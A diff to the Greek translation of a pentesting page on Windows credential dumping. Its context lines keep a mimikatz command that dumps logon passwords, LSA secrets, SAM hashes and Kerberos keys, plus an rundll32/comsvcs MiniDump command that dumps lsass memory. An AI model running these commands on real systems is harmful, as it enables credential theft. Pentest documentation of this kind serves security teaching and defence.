@@ -18,7 +18,7 @@ lsadump::sam
 mimikatz "privilege::debug" "token::elevate" "sekurlsa::logonpasswords" "lsadump::lsa /inject" "lsadump::sam" "lsadump::cache" "sekurlsa::ekeys" "exit"
 ```
 
-**Μάθετε τι άλλο μπορεί να κάνει το Mimikatz σε** [**αυτή τη σελίδα**](credentials-mimikatz.md).
+**Βρείτε και άλλα πράγματα που μπορεί να κάνει το Mimikatz στη** [**σελίδα αυτή**](credentials-mimikatz.md).
 
 ### Invoke-Mimikatz
 
@@ -94,7 +94,7 @@ mimikatz # sekurlsa::logonPasswords
 rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump <lsass pid> lsass.dmp full
 ```
 
-**Μπορείτε να αυτοματοποιήσετε αυτήν τη διαδικασία με** [**lssasy**](https://github.com/Hackndo/lsassy).
+**Μπορείτε να αυτοματοποιήσετε αυτήν τη διαδικασία με το** [**lssasy**](https://github.com/Hackndo/lsassy).
 
 ### <span class="translation-source-anchor" id="dumping-lsass-with-task-manager"></span>**Απόρριψη μνήμης του lsass με τη Διαχείριση εργασιών**
 
